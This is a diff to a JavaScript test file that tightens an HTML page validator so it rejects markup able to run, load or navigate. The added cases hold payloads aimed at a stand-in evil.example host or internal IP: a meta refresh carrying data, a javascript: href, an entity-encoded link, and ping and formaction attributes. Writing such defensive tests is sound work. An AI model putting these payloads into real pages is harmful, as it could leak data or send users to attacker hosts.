@@ -23,9 +23,15 @@ test("confirmed heads of one service, newest first, unconfirmed and other servic
   assert.deepEqual(confirmedHeadsOf(rows, "axiom"), []);
 });
 
-test("only a bounded HTML document without script elements is accepted", () => {
+test("only a bounded HTML document that cannot run, load or navigate is accepted", () => {
   assert.equal(validatePage("<!doctype html><html><body>ok</body></html>"), null);
   assert.equal(validatePage("\n  <!DOCTYPE html><p>ok"), null);
+  assert.equal(
+    validatePage(
+      '<!doctype html><a href="#tasks">t</a><a href=#x>x</a><style>p{color:red}</style>',
+    ),
+    null,
+  );
   assert.equal(validatePage(""), "empty output");
   assert.equal(validatePage(undefined), "empty output");
   assert.equal(validatePage("<html>no doctype</html>"), "not an HTML document");
@@ -38,6 +44,43 @@ test("only a bounded HTML document without script elements is accepted", () => {
     "page contains a script element",
   );
   assert.equal(validatePage(`<!doctype html>${"x".repeat(maxPageBytes)}`), "page too large");
+  // CSP does not govern top-level navigation, so anything that navigates or loads is refused.
+  for (const [html, element] of [
+    ['<meta http-equiv="refresh" content="0;url=https://evil.example/?d=AXL-1">', "meta"],
+    ["< META http-equiv=refresh content=0>", "meta"],
+    ['<link rel="dns-prefetch" href="//evil.example">', "link"],
+    ['<base href="https://evil.example/">', "base"],
+    ['<iframe src="http://192.168.0.1/"></iframe>', "iframe"],
+    ['<object data="x"></object>', "object"],
+    ['<embed src="x">', "embed"],
+    ['<form action="http://evil.example"><button>go</button></form>', "form"],
+    ['<svg><a href="https://evil.example"><text>x</text></a></svg>', "svg"],
+    ["<portal src=x></portal>", "portal"],
+  ]) {
+    assert.equal(
+      validatePage(`<!doctype html>${html}`),
+      `page contains a ${element} element`,
+      html,
+    );
+  }
+  for (const [html, attribute] of [
+    ['<a href="https://evil.example/?d=x">x</a>', "href"],
+    ["<a href='//evil.example'>x</a>", "href"],
+    ["<a href=http://192.168.0.1/admin>x</a>", "href"],
+    ['<a/href="javascript:alert(1)">x</a>', "href"],
+    ['<a title="t"href="/x">x</a>', "href"],
+    ['<a href="&#104;ttps://evil.example">x</a>', "href"],
+    ['<img src="data:image/png;base64,AA">', "src"],
+    ['<a ping="https://evil.example" href="#x">x</a>', "ping"],
+    ['<button formaction="https://evil.example">x</button>', "formaction"],
+    ['<td background="https://evil.example/x.png">', "background"],
+  ]) {
+    assert.equal(
+      validatePage(`<!doctype html>${html}`),
+      `page contains a ${attribute} that leaves the page`,
+      html,
+    );
+  }
 });
 
 test("the trusted runner only parses the snapshot and renders the page", () => {
